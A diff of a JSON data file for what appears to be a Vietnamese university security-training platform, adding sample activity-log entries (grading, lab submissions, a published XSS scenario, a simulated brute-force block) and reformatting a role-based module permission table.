+    },
+    {
+      "id": 2,
+      "actor": "Quản trị Hệ thống",
+      "role": "admin",
+      "action": "DISABLE_USER",
+      "detail": "Vô hiệu hóa tài khoản demo khoa.dv@e.tlu.edu.vn",
+      "severity": "warning",
+      "createdAt": "2026-12-08T10:00:00Z"
+    },
+    {
+      "id": 3,
+      "actor": "TS. Nguyễn Quang Minh",
+      "role": "teacher",
+      "action": "GRADE_SUBMISSION",
+      "detail": "Chấm bài #1 của SV Trần Xuân Bách: 90/100 (Đạt)",
+      "severity": "info",
+      "createdAt": "2026-12-09T09:15:00Z"
+    },
+    {
+      "id": 4,
+      "actor": "Hệ thống Bảo vệ",
+      "role": "system",
+      "action": "RATE_LIMIT_TEST",
+      "detail": "Chặn mô phỏng 5 lần đăng nhập sai liên tiếp (Anti Brute-Force)",
+      "severity": "danger",
+      "createdAt": "2026-12-10T14:22:00Z"
+    },
+    {
+      "id": 5,
+      "actor": "ThS. Lê Thu Hương",
+      "role": "teacher",
+      "action": "PUBLISH_SCENARIO",
+      "detail": "Xuất bản kịch bản Stored XSS chèn mã đánh cắp Cookie",
+      "severity": "info",
+      "createdAt": "2026-12-11T09:30:00Z"
+    },
+    {
+      "id": 6,
+      "actor": "TRẦN XUÂN BÁCH",
+      "role": "student",
+      "action": "SUBMIT_LAB",
+      "detail": "Nộp báo cáo thực hành SQL Injection & Phòng thủ",
+      "severity": "info",
+      "createdAt": "2026-12-11T16:40:00Z"
+    }
   ],
   "modulePermissions": [
-    { "id": 1, "module": "Attack Simulation (Toàn bộ 6 kịch bản)", "visitor": false, "student": true, "teacher": true, "admin": true },
-    { "id": 2, "module": "Attack Preview (2 kịch bản mẫu công khai)", "visitor": true, "student": true, "teacher": true, "admin": true },
-    { "id": 3, "module": "Security Awareness Quiz & Nộp bài", "visitor": false, "student": true, "teacher": true, "admin": true },
-    { "id": 4, "module": "Crypto & Auth Lab (AES/RSA/SHA-256/MFA)", "visitor": false, "student": true, "teacher": true, "admin": true },
-    { "id": 5, "module": "Xây dựng Kịch bản, Bài tập & Chấm điểm", "visitor": false, "student": false, "teacher": true, "admin": true },
-    { "id": 6, "module": "Quản lý Tài khoản & Chính sách Mật khẩu", "visitor": false, "student": false, "teacher": false, "admin": true }
+    {
+      "id": 1,
+      "module": "Attack Simulation (Toàn bộ 6 kịch bản)",
+      "visitor": false,
+      "student": true,
+      "teacher": true,
+      "admin": true
+    },
+    {
+      "id": 2,
+      "module": "Attack Preview (2 kịch bản mẫu công khai)",
+      "visitor": true,
+      "student": true,
+      "teacher": true,
+      "admin": true
+    },
+    {
+      "id": 3,
+      "module": "Security Awareness Quiz & Nộp bài",
+      "visitor": false,
+      "student": true,
+      "teacher": true,
+      "admin": true
+    },
+    {
+      "id": 4,
+      "module": "Crypto & Auth Lab (AES/RSA/SHA-256/MFA)",
+      "visitor": false,
+      "student": true,
+      "teacher": true,
+      "admin": true
+    },
+    {
+      "id": 5,
+      "module": "Xây dựng Kịch bản, Bài tập & Chấm điểm",
+      "visitor": false,
+      "student": false,
+      "teacher": true,
+      "admin": true
+    },
+    {
+      "id": 6,
+      "module": "Quản lý Tài khoản & Chính sách Mật khẩu",
+      "visitor": false,
+      "student": false,
+      "teacher": false,
+      "admin": true
+    }
   ]
 }
